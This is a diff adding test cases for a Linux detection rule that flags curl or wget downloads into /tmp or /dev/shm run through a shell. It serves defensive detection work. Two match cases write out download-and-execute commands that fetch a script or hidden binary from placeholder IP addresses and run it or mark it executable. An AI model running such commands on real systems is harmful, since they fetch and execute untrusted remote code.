@@ -1,0 +1,25 @@
+rule: linux/process_creation/proc_creation_lnx_curl_wget_exec_tmp.yml
+description: >
+  A downloader writes to a world-writable temporary directory and is invoked through a shell.
+  Benign curl/wget usage and shell commands that merely touch /tmp must not match.
+cases:
+  - name: shell downloads and executes a script from tmp
+    expect: match
+    events:
+      - Image: /usr/bin/bash
+        CommandLine: 'sh -c "/usr/bin/curl -fsSL http://198.51.100.23/bootstrap.sh -o /tmp/bootstrap.sh && sh /tmp/bootstrap.sh"'
+  - name: wget writes to dev shm
+    expect: match
+    events:
+      - Image: /usr/bin/sh
+        CommandLine: 'sh -c "/usr/bin/wget -q http://203.0.113.9/x -O /dev/shm/.x; chmod +x /dev/shm/.x"'
+  - name: curl version check
+    expect: no_match
+    events:
+      - Image: /usr/bin/bash
+        CommandLine: 'sh -c "/usr/bin/curl --version"'
+  - name: ordinary script under tmp
+    expect: no_match
+    events:
+      - Image: /usr/bin/bash
+        CommandLine: 'bash -c "cd /tmp/myapp && ./run-tests.sh"'
